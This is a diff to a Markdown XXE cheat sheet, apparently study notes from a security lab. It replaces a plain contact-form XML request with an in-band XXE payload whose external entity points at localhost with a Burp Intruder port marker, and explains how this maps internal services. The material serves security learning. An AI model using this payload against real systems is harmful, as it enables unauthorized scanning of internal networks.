@@ -22,14 +22,18 @@ Used when no response is reflected (blind XXE).
 
 ## Internal Network Scanning (Burp Intruder + In-Band XXE)
 ```
-<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ELEMENT foo ANY >
+  <!ENTITY xxe SYSTEM "http://localhost:§10§/" >
+]>
 <contact>
-  <name>test</name>
-  <email>hello@test.thm</email>
-  <message>wsedftrhyu</message>
+  <name>&xxe;</name>
+  <email>test@test.com</email>
+  <message>test</message>
 </contact>
 
 ```
-What it does:
-This base XML request is sent through Burp Intruder while injecting in‑band XXE payloads that reference internal IPs or services.
-Differences in responses (timeouts, errors, data returned) are used to identify live internal hosts and open services.
+### What it does:
+Forces the XML parser to make an HTTP request to internal services by resolving the external entity.
+The §10§ marker is used with Burp Intruder to iterate over ports or paths on localhost.
+By observing response content, status codes, or timing differences, internal services can be discovered and mapped from within the target’s network.
